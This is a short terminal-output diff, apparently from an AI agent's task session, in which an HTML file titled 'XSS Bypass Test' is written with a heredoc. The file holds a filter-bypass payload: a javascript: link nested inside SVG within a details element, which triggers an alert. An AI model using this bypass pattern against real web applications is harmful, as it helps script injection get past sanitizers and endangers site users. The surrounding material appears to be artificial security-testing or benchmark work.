@@ -1,0 +1,22 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+>     <details open>
+>         <summary>Click me</summary>
+>         <svg>
+>             <a href="javascript:alert('XSS Bypass Successful!')">
+>                 <text x="20" y="20">Hidden Link</text>
+>             </a>
+>         </svg>
+>     </details>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
